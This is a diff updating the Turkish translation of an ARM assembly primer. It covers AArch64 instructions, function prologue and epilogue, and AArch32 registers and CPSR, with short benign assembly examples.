+  - **PC'ye göre adresleme**: Bu durumda yüklenecek adres, PC yazmacına göre hesaplanır.
+    - `ldr x1, =_start`; bu, `_start` simgesinin başladığı adresi geçerli PC'ye göre x1'e yükler.
+- **`str`**: Bir değeri **yazmaçtan** **belleğe** **kaydeder** .
+  - Örnek: `str x0, [x1]` — `x0`'daki değer, `x1`'in gösterdiği bellek konumuna kaydedilir.
+- **`ldp`**: **Yazmaç çiftini yükler**. Bu yönerge, **ardışık bellek** konumlarından **iki yazmaç yükler** . Bellek adresi genellikle başka bir yazmaçtaki değere ofset eklenerek oluşturulur.
+  - Örnek: `ldp x0, x1, [x2]` — `x0` ve `x1`, sırasıyla `x2` ve `x2 + 8` adreslerindeki bellek konumlarından yüklenir.
+- **`stp`**: **Yazmaç çiftini kaydeder**. Bu yönerge, **ardışık bellek** konumlarına **iki yazmaç kaydeder** . Bellek adresi genellikle başka bir yazmaçtaki değere ofset eklenerek oluşturulur.
+  - Örnek: `stp x0, x1, [sp]` — Bu, `x0` ve `x1` değerlerini sırasıyla `sp` ve `sp + 8` adreslerindeki bellek konumlarına kaydeder.
+  - `stp x0, x1, [sp, #16]!` — Bu, `x0` ve `x1` değerlerini sırasıyla `sp+16` ve `sp + 24` adreslerindeki bellek konumlarına kaydeder ve `sp` değerini `sp+16` olarak günceller.
+- **`add`**: İki yazmacın değerlerini **toplar** ve sonucu bir yazmaca kaydeder.
+  - Sözdizimi: add(s) Xn1, Xn2, Xn3 | #imm, \[shift #N | RRX]
+    - Xn1 -> Hedef
+    - Xn2 -> İşlenen 1
+    - Xn3 | #imm -> İşlenen 2 (yazmaç veya sabit değer)
+    - \[shift #N | RRX] -> Kaydırma uygula veya RRX çağır
+  - Örnek: `add x0, x1, x2` — `x1` ve `x2` değerlerini toplar ve sonucu `x0` yazmacına kaydeder.
+  - `add x5, x5, #1, lsl #12` — Bu, 4096'ya eşittir (1'i 12 kez sola kaydırma) -> 1 0000 0000 0000 0000
+  - **`adds`** Bir `add` işlemi gerçekleştirir ve bayrakları günceller.
+- **`sub`**: İki yazmacın değerlerini **çıkarır** ve sonucu bir yazmaca kaydeder.
+  - **`add`** **sözdizimine** bakın.
+  - Örnek: `sub x0, x1, x2` — `x1` değerinden `x2` değerini çıkarır ve sonucu `x0` yazmacına kaydeder.
+  - **`subs`** sub işlemine benzer, ancak bayrağı günceller.
+- **`mul`**: **İki yazmacın** değerlerini **çarpar** ve sonucu bir yazmaca kaydeder.
+  - Örnek: `mul x0, x1, x2` — `x1` ve `x2` değerlerini çarpar ve sonucu `x0` yazmacına kaydeder.
+- **`div`**: Bir yazmacın değerini başka bir yazmacın değerine **böler** ve sonucu bir yazmaca kaydeder.
+  - Örnek: `div x0, x1, x2` — `x1` değerini `x2` değerine böler ve sonucu `x0` yazmacına kaydeder.
 - **`lsl`**, **`lsr`**, **`asr`**, **`ror`, `rrx`**:
-- **Logical shift left**: Sondan 0'lar ekleyerek diğer bitleri ileri taşır (n kez 2 ile çarpma)
-- **Logical shift right**: Başlangıca 1'ler ekleyerek diğer bitleri geriye taşır (unsigned durumda n kez 2'ye bölme)
-- **Arithmetic shift right**: **`lsr`** gibidir; ancak en significant bit 1 ise 0 eklemek yerine **1'ler eklenir** (signed durumda n kez 2'ye bölme)
-- **Rotate right**: **`lsr`** gibidir; ancak sağdan çıkarılan ne varsa sola eklenir
-- **Rotate Right with Extend**: **`ror`** gibidir, ancak carry flag "en significant bit" olarak kullanılır. Carry flag bit 31'e, çıkarılan bit ise carry flag'e taşınır.
-- **`bfm`**: **Bit Field Move**; bu işlemler bir değerden **`0...n` bit'lerini kopyalar** ve bunları **`m..m+n`** konumlarına yerleştirir. **`#s`**, **en soldaki bit** konumunu; **`#r`** ise sağa rotate miktarını belirtir.
-- Bitfield move: `BFM Xd, Xn, #r`
-- Signed Bitfield move: `SBFM Xd, Xn, #r, #s`
-- Unsigned Bitfield move: `UBFM Xd, Xn, #r, #s`
-- **Bitfield Extract and Insert:** Bir register'dan bitfield'ı kopyalar ve başka bir register'a kopyalar.
-- **`BFI X1, X2, #3, #4`** X2'den 4 biti alır ve X1'in 3. bitinden başlayarak ekler
-- **`BFXIL X1, X2, #3, #4`** X2'nin 3. bitinden dört bit çıkarır ve bunları X1'e kopyalar
-- **`SBFIZ X1, X2, #3, #4`** X2'den 4 biti sign-extend eder ve sağ bitleri sıfırlayarak bit konumu 3'ten başlayarak X1'e ekler
-- **`SBFX X1, X2, #3, #4`** X2'den bit 3'ten başlayan 4 biti çıkarır, sign-extend eder ve sonucu X1'e yerleştirir
-- **`UBFIZ X1, X2, #3, #4`** X2'den 4 biti zero-extend eder ve sağ bitleri sıfırlayarak bit konumu 3'ten başlayarak X1'e ekler
-- **`UBFX X1, X2, #3, #4`** X2'den bit 3'ten başlayan 4 biti çıkarır ve zero-extended sonucu X1'e yerleştirir.
-- **Sign Extend To X:** Bir değer üzerinde işlem yapabilmek için değerinin işaretini (veya unsigned sürümünde yalnızca 0'lar ekleyerek) genişletir:
-- **`SXTB X1, W2`** 64 bit'i doldurmak için bir byte'ın işaretini **W2'den X1'e** genişletir (`W2`, `X2`'nin yarısıdır)
-- **`SXTH X1, W2`** 64 bit'i doldurmak için 16-bit bir sayının işaretini **W2'den X1'e** genişletir
-- **`SXTW X1, W2`** 64 bit'i doldurmak için bir byte'ın işaretini **W2'den X1'e** genişletir
-- **`UXTB X1, W2`** 64 bit'i doldurmak için **W2'den X1'e** bir byte'a 0'lar (unsigned) ekler
-- **`extr`:** Belirtilen **birleştirilmiş register çifti** içinden bit'leri çıkarır.
-- Example: `EXTR W3, W2, W1, #3` Bu işlem **W1+W2'yi birleştirir**, **W2'nin 3. bitinden W1'in 3. bitine kadar** olan kısmı alır ve W3'e saklar.
-- **`cmp`**: İki register'ı **karşılaştırır** ve condition flag'lerini ayarlar. Destination register'ını zero register'a ayarlayan bir **`subs` alias'ıdır**. `m == n` olup olmadığını bilmek için kullanışlıdır.
-- **`subs` ile aynı syntax'ı** destekler
-- Example: `cmp x0, x1` — `x0` ve `x1` değerlerini karşılaştırır ve condition flag'lerini buna göre ayarlar.
-- **`cmn`**: **Compare negative** operand. Bu durumda **`adds` alias'ıdır** ve aynı syntax'ı destekler. `m == -n` olup olmadığını bilmek için kullanışlıdır.
-- **`ccmp`**: Conditional comparison; yalnızca önceki bir karşılaştırma doğruysa gerçekleştirilen ve nzcv bit'lerini özel olarak ayarlayan bir karşılaştırmadır.
-- `cmp x1, x2; ccmp x3, x4, 0, NE; blt _func` -> x1 != x2 ve x3 < x4 ise func'a atla
-- Bunun nedeni **`ccmp`**'nin yalnızca **önceki `cmp`, `NE` ise** çalıştırılmasıdır; değilse `nzcv` bit'leri 0'a ayarlanır (bu da `blt` karşılaştırmasını sağlamaz).
-- Bu işlem `ccmn` olarak da kullanılabilir (`cmp` ile `cmn` arasındaki fark gibi negatif sürüm).
-- **`tst`**: Karşılaştırmadaki değerlerden herhangi ikisinin de 1 olup olmadığını kontrol eder (sonucu hiçbir yerde saklamadan ANDS gibi çalışır). Bir register'ı bir değerle kontrol etmek ve bu değerde belirtilen register bitlerinden herhangi birinin 1 olup olmadığını görmek için kullanışlıdır.
-- Example: `tst X1, #7` X1'in son 3 bitinden herhangi birinin 1 olup olmadığını kontrol eder
-- **`teq`**: Sonucu discard eden XOR işlemi
-- **`b`**: Unconditional Branch
-- Example: `b myFunction`
-- Bunun link register'ını return address ile doldurmayacağını unutmayın (geri dönmesi gereken subroutine call'ları için uygun değildir)
-- **`bl`**: Link ile **Branch**; bir **subroutine'i çağırmak** için kullanılır. **Return address'i `x30`'da** saklar.
-- Example: `bl myFunction` — `myFunction` function'ını çağırır ve return address'i `x30`'da saklar.
-- Bunun link register'ını return address ile doldurmayacağını unutmayın (geri dönmesi gereken subroutine call'ları için uygun değildir)
-- **`blr`**: Register'a Link ile **Branch**; hedefi bir **register'da belirtilen** bir **subroutine'i çağırmak** için kullanılır. Return address'i `x30`'da saklar. (Bu
-- Example: `blr x1` — Adresi `x1` içinde bulunan function'ı çağırır ve return address'i `x30`'da saklar.
-- **`ret`**: Genellikle **`x30`** içindeki address'i kullanarak **subroutine'den return** eder.
-- Example: `ret` — `x30` içindeki return address'i kullanarak mevcut subroutine'den return eder.
-- **`b.<cond>`**: Conditional branch'ler
-- **`b.eq`**: Önceki `cmp` instruction'ına göre **eşitse branch** yapar.
-- Example: `b.eq label` — Önceki `cmp` instruction'ı iki eşit değer bulduysa `label`'a atlar.
-- **`b.ne`**: **Eşit değilse Branch** yapar. Bu instruction, önceki bir comparison instruction tarafından ayarlanan condition flag'lerini kontrol eder; karşılaştırılan değerler eşit değilse bir label'a veya address'e branch yapar.
-- Example: `cmp x0, x1` instruction'ından sonra `b.ne label` — `x0` ve `x1` değerleri eşit değilse `label`'a atlar.
-- **`cbz`**: **Compare and Branch on Zero**. Bir register'ı sıfırla karşılaştırır; eşitse bir label'a veya address'e branch yapar.
-- Example: `cbz x0, label` — `x0` değeri sıfırsa `label`'a atlar.
-- **`cbnz`**: **Compare and Branch on Non-Zero**. Bir register'ı sıfırla karşılaştırır; eşit değilse bir label'a veya address'e branch yapar.
-- Example: `cbnz x0, label` — `x0` değeri sıfır değilse `label`'a atlar.
-- **`tbnz`**: Bit'i test eder ve sıfır değilse branch yapar
-- Example: `tbnz x0, #8, label`
-- **`tbz`**: Bit'i test eder ve sıfırsa branch yapar
-- Example: `tbz x0, #8, label`
-- **Conditional select operations**: Davranışı conditional bit'lere göre değişen işlemlerdir.
-- `csel Xd, Xn, Xm, cond` -> `csel X0, X1, X2, EQ` -> Doğruysa X0 = X1, yanlışsa X0 = X2
-- `csinc Xd, Xn, Xm, cond` -> Doğruysa Xd = Xn, yanlışsa Xd = Xm + 1
-- `cinc Xd, Xn, cond` -> Doğruysa Xd = Xn + 1, yanlışsa Xd = Xn
-- `csinv Xd, Xn, Xm, cond` -> Doğruysa Xd = Xn, yanlışsa Xd = NOT(Xm)
-- `cinv Xd, Xn, cond` -> Doğruysa Xd = NOT(Xn), yanlışsa Xd = Xn
-- `csneg Xd, Xn, Xm, cond` -> Doğruysa Xd = Xn, yanlışsa Xd = - Xm
-- `cneg Xd, Xn, cond` -> Doğruysa Xd = - Xn, yanlışsa Xd = Xn
-- `cset Xd, Xn, Xm, cond` -> Doğruysa Xd = 1, yanlışsa Xd = 0
-- `csetm Xd, Xn, Xm, cond` -> Doğruysa Xd = \<all 1>, yanlışsa Xd = 0
-- **`adrp`**: Bir **symbol'ün page address**'ini hesaplar ve bir register'a saklar.
-- Example: `adrp x0, symbol` — `symbol`'ün page address'ini hesaplar ve `x0`'da saklar.
-- **`ldrsw`**: Memory'den signed **32-bit** bir değer **yükler** ve bunu 64 bit'e **sign-extend** eder. Yaygın SWITCH durumları için kullanılır.
-- Example: `ldrsw x0, [x1]` — `x1` tarafından gösterilen memory location'dan signed 32-bit bir değer yükler, bunu 64 bit'e sign-extend eder ve `x0`'da saklar.
-- **`stur`**: Başka bir register'dan alınan offset'i kullanarak bir **register değerini memory location'a saklar**.
-- Example: `stur x0, [x1, #4]` — `x0` değerini, mevcut olarak `x1`'de bulunan address'ten 4 byte daha büyük olan memory address'ine saklar.
-- **`svc`** : Bir **system call** gerçekleştirir. "Supervisor Call" anlamına gelir. Processor bu instruction'ı çalıştırdığında **user mode'dan kernel mode'a geçer** ve **kernel'in system call handling** kodunun bulunduğu memory'deki belirli bir konuma atlar.
+  - **Mantıksal sola kaydırma**: Diğer bitleri ileri kaydırırken sona 0'lar ekler (2'nin n katı kadar çarpar).
+  - **Mantıksal sağa kaydırma**: Diğer bitleri geriye kaydırırken başa 1'ler ekler (işaretsiz sayılarda 2'nin n katına böler).
+  - **Aritmetik sağa kaydırma**: **`lsr`** gibidir, ancak en anlamlı bit 1 olduğunda 0 eklemek yerine **1'ler eklenir** (işaretli sayılarda 2'nin n katına böler).
+  - **Sağa döndürme**: **`lsr`** gibidir, ancak sağdan çıkarılan bitler sola eklenir.
+  - **Taşıma bitiyle sağa döndürme**: **`ror`** gibidir, ancak taşıma bayrağı “en anlamlı bit” olarak kullanılır. Böylece taşıma bayrağı 31. bite, çıkarılan bit ise taşıma bayrağına taşınır.
+- **`bfm`**: **Bit Alanı Taşıma**, bu işlemler bir değerdeki **`0...n`** bitlerini kopyalar ve bunları **`m..m+n`** konumlarına yerleştirir. **`#s`** , **en soldaki bit** konumunu; **`#r`** ise **sağa döndürme miktarını** belirtir.
+  - Bit alanı taşıma: `BFM Xd, Xn, #r`
+  - İşaretli bit alanı taşıma: `SBFM Xd, Xn, #r, #s`
+  - İşaretsiz bit alanı taşıma: `UBFM Xd, Xn, #r, #s`
+- **Bit Alanı Çıkarma ve Ekleme:** Bir bit alanını bir yazmaçtan kopyalar ve başka bir yazmaca aktarır.
+  - **`BFI X1, X2, #3, #4`** X2'den 4 biti X1'in 3. bitinden başlayarak ekler
+  - **`BFXIL X1, X2, #3, #4`** X2'nin 3. bitinden başlayarak dört biti çıkarır ve X1'e kopyalar
+  - **`SBFIZ X1, X2, #3, #4`** X2'den 4 biti işaret genişletmesiyle alır ve sağdaki bitleri sıfırlayarak 3. bit konumundan başlayıp X1'e ekler
+  - **`SBFX X1, X2, #3, #4`** X2'den 3. bitten başlayarak 4 biti çıkarır, işaret genişletmesi uygular ve sonucu X1'e yerleştirir
+  - **`UBFIZ X1, X2, #3, #4`** X2'den 4 biti sıfır genişletmesiyle alır ve sağdaki bitleri sıfırlayarak 3. bit konumundan başlayıp X1'e ekler
+  - **`UBFX X1, X2, #3, #4`** X2'den 3. bitten başlayarak 4 biti çıkarır ve sıfır genişletmesi uygulanmış sonucu X1'e yerleştirir.
+- **X'e İşaret Genişletme:** Bir değerle işlem yapabilmek için işaretini genişletir (veya işaretsiz sürümde yalnızca 0 ekler):
+  - **`SXTB X1, W2`** 64 biti doldurmak için bir baytın işaretini **W2'den X1'e** genişletir (`W2`, `X2`'nin yarısıdır)
+  - **`SXTH X1, W2`** 64 biti doldurmak için 16 bitlik bir sayının işaretini **W2'den X1'e** genişletir
+  - **`SXTW X1, W2`** 64 biti doldurmak için bir baytın işaretini **W2'den X1'e** genişletir
+  - **`UXTB X1, W2`** 64 biti doldurmak için **W2'deki bir bayta** sıfırlar (işaretsiz) ekleyerek X1'e aktarır
+- **`extr`:** Belirtilen **birleştirilmiş yazmaç çiftinden** bitleri çıkarır.
+  - Örnek: `EXTR W3, W2, W1, #3` Bu işlem **W1+W2'yi birleştirir** , **W2'nin 3. bitinden W1'in 3. bitine kadar olan bitleri** alır ve W3'e kaydeder.
+- **`cmp`**: İki yazmacı **karşılaştırır** ve koşul bayraklarını ayarlar. Bu, hedef yazmacı sıfır yazmacına ayarlayan bir **`subs` takma adıdır** . `m == n` olup olmadığını anlamak için kullanışlıdır.
+  - **`subs` ile aynı söz dizimini** destekler
+  - Örnek: `cmp x0, x1` — Bu işlem `x0` ve `x1` içindeki değerleri karşılaştırır ve koşul bayraklarını buna göre ayarlar.
+- **`cmn`**: **Negatif operandı karşılaştırır** . Bu durumda **`adds` komutunun bir takma adıdır** ve aynı sözdizimini destekler. `m == -n` ise bilmekte fayda var.
+- **`ccmp`**: Koşullu karşılaştırma; yalnızca önceki bir karşılaştırma doğruysa gerçekleştirilir ve özellikle nzcv bitlerini ayarlar.
+  - `cmp x1, x2; ccmp x3, x4, 0, NE; blt _func` -> x1 != x2 ve x3 < x4 ise func'a atla
+    - Bunun nedeni, **`ccmp`** komutunun yalnızca **önceki `cmp` sonucu `NE` ise** yürütülmesidir. Değilse `nzcv` bitleri 0 olarak ayarlanır (bu da `blt` karşılaştırma koşulunu sağlamaz).
+    - Bu, `ccmn` biçiminde de kullanılabilir (negatif olanı; `cmp` ile `cmn` arasındaki fark gibi).
+- **`tst`**: Karşılaştırmadaki değerlerden herhangi ikisinin de 1 olup olmadığını denetler (sonucu hiçbir yere kaydetmeden ANDS işlemi yapar). Bir yazmaç değerini denetlemek ve bu değerde belirtilen yazmaç bitlerinden herhangi birinin 1 olup olmadığını kontrol etmek için kullanışlıdır.
+  - Örnek: `tst X1, #7` X1'in son 3 bitinden herhangi birinin 1 olup olmadığını denetler
+- **`teq`**: Sonucu yok sayan XOR işlemi
+- **`b`**: Koşulsuz dallanma
+  - Örnek: `b myFunction`
+  - Bunun bağlantı yazmacını dönüş adresiyle doldurmayacağını unutmayın (geri dönmesi gereken alt yordam çağrıları için uygun değildir).
+- **`bl`**: Bağlantılı **dallanma** ; bir **alt yordamı** **çağırmak** için kullanılır. **Dönüş adresini `x30` içine kaydeder**.
+  - Örnek: `bl myFunction` — Bu, `myFunction` işlevini çağırır ve dönüş adresini `x30` içine kaydeder.
+  - Bunun bağlantı yazmacını dönüş adresiyle doldurmayacağını unutmayın (geri dönmesi gereken alt yordam çağrıları için uygun değildir).
+- **`blr`**: Bağlantı Yazmacıyla **dallanma** ; hedefin **belirtildiği** bir **alt yordamı** **çağırmak** için kullanılır; hedef bir **yazmaçta**. Dönüş adresini `x30` içine kaydeder. (Bu
+  - Örnek: `blr x1` — Bu, adresi `x1` içinde bulunan işlevi çağırır ve dönüş adresini `x30` içine kaydeder.
+- **`ret`**: Genellikle **`x30`** içindeki adresi kullanarak **alt yordamdan** **döner** .
+  - Örnek: `ret` — Bu, `x30` içindeki dönüş adresini kullanarak geçerli alt yordamdan döner.
+- **`b.<cond>`**: Koşullu dallanmalar
+  - **`b.eq`**: Önceki `cmp` komutuna dayalı olarak **eşitse dallanır**.
+    - Örnek: `b.eq label` — Önceki `cmp` komutu iki değerin eşit olduğunu belirlediyse `label`'a dallanır.
+  - **`b.ne`**: **Eşit değilse dallanır**. Bu komut koşul bayraklarını (önceki bir karşılaştırma komutunun ayarladığı) denetler ve karşılaştırılan değerler eşit değilse bir etikete veya adrese dallanır.
+    - Örnek: `cmp x0, x1` komutundan sonra `b.ne label` — `x0` ve `x1` içindeki değerler eşit değilse `label`'a dallanır.
+- **`cbz`**: **Sıfırla Karşılaştır ve Dallan**. Bu komut bir yazmacı sıfırla karşılaştırır ve değerler eşitse bir etikete veya adrese dallanır.
+  - Örnek: `cbz x0, label` — `x0` içindeki değer sıfırsa `label` adresine atlar.
+- **`cbnz`**: **Sıfırdan Farklıysa Karşılaştır ve Dallan**. Bu komut bir yazmacı sıfırla karşılaştırır ve değerler eşit değilse bir etikete veya adrese dallanır.
+  - Örnek: `cbnz x0, label` — `x0` içindeki değer sıfırdan farklıysa `label` adresine atlar.
+- **`tbnz`**: Biti denetle ve sıfırdan farklıysa dallan
+  - Örnek: `tbnz x0, #8, label`
+- **`tbz`**: Biti denetle ve sıfırsa dallan
+  - Örnek: `tbz x0, #8, label`
+- **Koşullu seçme işlemleri**: Davranışı koşul bitlerine göre değişen işlemlerdir.
+  - `csel Xd, Xn, Xm, cond` -> `csel X0, X1, X2, EQ` -> Koşul doğruysa X0 = X1, yanlışsa X0 = X2
+  - `csinc Xd, Xn, Xm, cond` -> Koşul doğruysa Xd = Xn, yanlışsa Xd = Xm + 1
+  - `cinc Xd, Xn, cond` -> Koşul doğruysa Xd = Xn + 1, yanlışsa Xd = Xn
+  - `csinv Xd, Xn, Xm, cond` -> Koşul doğruysa Xd = Xn, yanlışsa Xd = NOT(Xm)
+  - `cinv Xd, Xn, cond` -> Koşul doğruysa Xd = NOT(Xn), yanlışsa Xd = Xn
+  - `csneg Xd, Xn, Xm, cond` -> Koşul doğruysa Xd = Xn, yanlışsa Xd = - Xm
+  - `cneg Xd, Xn, cond` -> Koşul doğruysa Xd = - Xn, yanlışsa Xd = Xn
+  - `cset Xd, Xn, Xm, cond` -> Koşul doğruysa Xd = 1, yanlışsa Xd = 0
+  - `csetm Xd, Xn, Xm, cond` -> Koşul doğruysa Xd = \<tümü 1>, yanlışsa Xd = 0
+- **`adrp`**: Bir **sembolün sayfa adresini** hesaplayıp bir yazmaca kaydeder.
+  - Örnek: `adrp x0, symbol` — `symbol` öğesinin sayfa adresini hesaplar ve `x0` yazmacına kaydeder.
+- **`ldrsw`**: Bellekten işaretli **32 bitlik** bir değeri **yükler** ve işaretini **64 bite genişletir** . Bu, yaygın SWITCH durumlarında kullanılır.
+  - Örnek: `ldrsw x0, [x1]` — `x1` tarafından gösterilen bellek konumundan işaretli 32 bitlik bir değer yükler, işaretini 64 bite genişletir ve `x0` yazmacına kaydeder.
+- **`stur`**: Başka bir yazmaçtan alınan ofseti kullanarak **bir yazmaç değerini bellek konumuna kaydeder**.
+  - Örnek: `stur x0, [x1, #4]` — `x0` içindeki değeri, `x1` içindeki geçerli adresten 4 bayt daha ilerideki bellek adresine kaydeder.
+- **`svc`** : Bir **sistem çağrısı** yapar. "Supervisor Call" (Süpervizör Çağrısı) anlamına gelir. İşlemci bu komutu yürüttüğünde **kullanıcı kipinden çekirdek kipine geçer** ve **çekirdeğin sistem çağrısı işleme** kodunun bulunduğu bellekteki belirli bir konuma atlar.
 
-- Example:
+  - Example:
 
-```armasm
-mov x8, 93  ; Load the system call number for exit (93) into register x8.
-mov x0, 0   ; Load the exit status code (0) into register x0.
-svc 0       ; Make the system call.
-```
+    ```armasm
+    mov x8, 93  ; Load the system call number for exit (93) into register x8.
+    mov x0, 0   ; Load the exit status code (0) into register x0.
+    svc 0       ; Make the system call.
+    ```
 
-### **Function Prologue**
+### <span class="translation-source-anchor" id="function-prologue"></span>**Fonksiyon Ön Bölümü**
 
-1. **Link register'ı ve frame pointer'ı stack'e kaydetme**:
+1. **Bağlantı yazmacını ve çerçeve işaretçisini yığına kaydedin**:
+
 ```armasm
 stp x29, x30, [sp, #-16]!  ; store pair x29 and x30 to the stack and decrement the stack pointer
 ```
-2. **Yeni frame pointer'ı ayarlayın**: `mov x29, sp` (mevcut function için yeni frame pointer'ı ayarlar)
-3. **Local variable'lar için stack'te alan ayırın** (gerekliyse): `sub sp, sp, <size>` (burada `<size>`, gereken byte sayısıdır)
 
-### **Function Epilogue**
+2. **Yeni çerçeve işaretçisini ayarlayın**: `mov x29, sp` (mevcut fonksiyon için yeni çerçeve işaretçisini ayarlar)
+3. **Yerel değişkenler için yığında yer ayırın** (gerekiyorsa): `sub sp, sp, <size>` (burada `<size>` gereken bayt sayısıdır)
 
-1. **Local variable'ların alanını serbest bırakın** (alan ayrıldıysa): `add sp, sp, <size>`
-2. **Link register'ı ve frame pointer'ı geri yükleyin**:
+### <span class="translation-source-anchor" id="function-epilogue"></span>**Fonksiyon Son Bölümü**
+
+1. **Yerel değişkenlerin ayırdığı alanı serbest bırakın (ayrılmışsa)**: `add sp, sp, <size>`
+2. **Bağlantı yazmacını ve çerçeve işaretçisini geri yükleyin**:
+
 ```armasm
 ldp x29, x30, [sp], #16  ; load pair x29 and x30 from the stack and increment the stack pointer
 ```
-3. **Dönüş**: `ret` (link register içindeki adresi kullanarak kontrolü caller'a döndürür)
 
-## ARM Common Memory Protections
+3. **Dönüş**: `ret` (bağlantı yazmacındaki adresi kullanarak denetimi çağırana geri verir)
+
+## <span class="translation-source-anchor" id="arm-common-memory-protections"></span>ARM Yaygın Bellek Korumaları
 
 {{#ref}}
 ../../../binary-exploitation/ios-exploiting/README.md
 {{#endref}}
 
-## AARCH32 Execution State
+## <span class="translation-source-anchor" id="aarch32-execution-state"></span>AARCH32 Yürütme Durumu
 
-Armv8-A, 32-bit programların çalıştırılmasını destekler. **AArch32**, **iki instruction set**'ten biriyle çalışabilir: **`A32`** ve **`T32`**; bunlar arasında **`interworking`** aracılığıyla geçiş yapılabilir.\
-**Privileged** 64-bit programlar, daha düşük yetkili 32-bit **exception level**'a bir exception level transfer gerçekleştirerek **32-bit programların çalıştırılmasını** planlayabilir.\
-64-bit'ten 32-bit'e geçişin, exception level'ın düşürülmesiyle gerçekleştiğine dikkat edin (örneğin EL1'deki 64-bit bir programın EL0'da bir programı tetiklemesi). Bu işlem, **`AArch32`** process thread'i çalıştırılmaya hazır olduğunda **`SPSR_ELx`** özel register'ının **4. bitinin** **1** olarak ayarlanmasıyla gerçekleştirilir; `SPSR_ELx`'in geri kalanı ise **`AArch32`** programının CPSR'sini depolar. Ardından privileged process, processor'ın **`AArch32`**'e geçerek CPSR'ye bağlı olarak A32 veya T32'ye girmesi için **`ERET`** instruction'ını çağırır**.**
+Armv8-A, 32 bit programların çalıştırılmasını destekler. **AArch32** , **iki komut kümesinden** birinde çalışabilir: **`A32`** ve **`T32`** ; **`interworking`** aracılığıyla aralarında geçiş yapabilir.\
+**Ayrıcalıklı** 64 bit programlar, daha düşük ayrıcalık düzeyindeki 32 bit ortama bir istisna düzeyi aktarımı gerçekleştirerek **32 bit programların yürütülmesini** zamanlayabilir.\
+64 bitten 32 bite geçişin, istisna düzeyi düşürülerek gerçekleştiğini unutmayın (örneğin, EL1'de çalışan 64 bit bir programın EL0'da bir programı tetiklemesi). Bu, **`SPSR_ELx`** özel yazmacının **4. bitini** **1'e ayarlayarak** `AArch32` işlem iş parçacığı yürütülmeye hazır olduğunda yapılır ve geri kalanı `SPSR_ELx`, **`AArch32`** programının CPSR değerini saklar. Ardından ayrıcalıklı işlem **`ERET`** komutunu çağırır; böylece işlemci, CPSR'ye bağlı olarak A32 veya T32 kipine girerek **`AArch32`** kipine geçer.
 
-**`interworking`**, CPSR'nin J ve T bitleri kullanılarak gerçekleşir. `J=0` ve `T=0`, **`A32`** anlamına gelir; `J=0` ve `T=1` ise **T32** anlamına gelir. Bu, instruction set'in T32 olduğunu belirtmek için temel olarak **en düşük bitin 1 olarak ayarlanması** şeklinde ifade edilebilir.\
-Bu işlem **interworking branch instructions** sırasında gerçekleştirilir; ancak PC destination register olarak ayarlandığında diğer instruction'larla da doğrudan gerçekleştirilebilir. Örnek:
+**`interworking`** , CPSR'nin J ve T bitleri kullanılarak gerçekleşir. `J=0` ve `T=0` **`A32`** anlamına gelir; `J=0` ve `T=1` ise **T32** anlamına gelir. Temel olarak bu, komut kümesinin T32 olduğunu belirtmek için **en düşük bitin 1 yapılması** anlamına gelir.\
+Bu bit **interworking dallanma komutları** sırasında ayarlanır; ancak PC hedef yazmaç olarak ayarlandığında başka komutlarla da doğrudan ayarlanabilir. Örnek:
 
 Başka bir örnek:
+
 ```armasm
 _start:
 .code 32                ; Begin using A32
-add r4, pc, #1      ; Here PC is already pointing to "mov r0, #0"
-bx r4               ; Swap to T32 mode: Jump to "mov r0, #0" + 1 (so T32)
+    add r4, pc, #1      ; Here PC is already pointing to "mov r0, #0"
+    bx r4               ; Swap to T32 mode: Jump to "mov r0, #0" + 1 (so T32)
 
 .code 16:
-mov r0, #0
-mov r0, #8
+    mov r0, #0
+    mov r0, #8
 ```
-### Register'lar
 
-16 adet 32-bit register vardır (r0-r15). **r0'dan r14'e kadar** olanlar **herhangi bir işlem** için kullanılabilir; ancak bazıları genellikle ayrılmıştır:
+### <span class="translation-source-anchor" id="registers"></span>Kayıtçılar
 
-- **`r15`**: Program sayacı (her zaman). Bir sonraki instruction'ın adresini içerir. A32'de mevcut adres + 8, T32'de mevcut adres + 4.
-- **`r11`**: Frame Pointer
-- **`r12`**: Prosedür içi çağrı register'ı
-- **`r13`**: Stack Pointer (Stack'in her zaman 16-byte hizalı olduğuna dikkat edin)
-- **`r14`**: Link Register
+16 adet 32 bitlik kayıtçı (r0-r15) vardır. **r0 ile r14 arasındakiler** **her türlü işlemde** kullanılabilir; ancak bazıları genellikle ayrılmıştır:
 
-Ayrıca register'lar, register değerlerini depolayan **`banked registries`** tarafından yedeklenir. Bu yapı, exception handling ve ayrıcalıklı işlemler sırasında **hızlı context switching** yapılmasını sağlar ve her seferinde register'ları manuel olarak kaydetme ve geri yükleme ihtiyacını ortadan kaldırır.\
-Bu işlem, işlemci modunun exception'ın yönlendirildiği **`SPSR`** register'ına **`CPSR`** içindeki işlemci durumunun kaydedilmesiyle yapılır. Exception'dan dönüşte ise **`CPSR`**, **`SPSR`**'dan geri yüklenir.
+- **`r15`**: Program sayacı (her zaman). Sonraki komutun adresini içerir. A32'de mevcut adres + 8, T32'de mevcut adres + 4.
+- **`r11`**: Çerçeve işaretçisi
+- **`r12`**: Yordam içi çağrı kayıtçısı
+- **`r13`**: Yığın işaretçisi (yığının her zaman 16 bayt hizalı olduğunu unutmayın)
+- **`r14`**: Bağlantı kayıtçısı
 
-### CPSR - Current Program Status Register
+Ayrıca kayıtçılar **`banked registries`** yedeklenir. Bunlar, kayıtçı değerlerini depolayarak istisna işleme ve ayrıcalıklı işlemler sırasında her seferinde kayıtçıları elle kaydedip geri yükleme gereğini ortadan kaldıran **hızlı bağlam değişimine** olanak sağlayan alanlardır.\
+Bu işlem, **istisnanın alındığı işlemci kipinin `CPSR` durumunu `SPSR` kayıtçısına kaydederek** gerçekleştirilir. İstisnadan dönüşte **`CPSR`** , **`SPSR`** kayıtçısından geri yüklenir.
 
-AArch32'de CPSR, AArch64'teki **`PSTATE`**'e benzer şekilde çalışır ve execution'ın daha sonra geri yüklenmesi için bir exception alındığında **`SPSR_ELx`** içinde de saklanır:
+### <span class="translation-source-anchor" id="cpsr---current-program-status-register"></span>CPSR - Geçerli Program Durum Kayıtçısı
+
+AArch32'de CPSR, AArch64'teki **`PSTATE`** 'e benzer şekilde çalışır ve istisna alındığında daha sonra yürütmeyi sürdürmek üzere **`SPSR_ELx`** içine de kaydedilir:
 
 <figure><img src="../../../images/image (1197).png" alt=""><figcaption></figcaption></figure>
 
 Alanlar birkaç gruba ayrılır:
 
-- Application Program Status Register (APSR): Arithmetic flag'leri; EL0'dan erişilebilir
-- Execution State Registers: Process davranışı (OS tarafından yönetilir).
+- Uygulama Program Durum Kayıtçısı (APSR): Aritmetik bayraklar; EL0'dan erişilebilir
